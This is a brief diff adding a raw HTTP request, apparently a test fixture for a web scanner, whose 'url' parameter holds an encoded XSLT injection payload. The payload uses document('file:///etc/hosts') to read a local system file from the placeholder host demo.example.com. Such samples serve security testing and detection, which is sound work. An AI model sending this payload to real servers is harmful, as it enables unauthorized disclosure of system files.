@@ -1,0 +1,4 @@
+GET /a?url=\u003Cxsl:for-each%20select%3D\u0022document(\u0027file:///etc/hosts\u0027)\u0022\u003E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
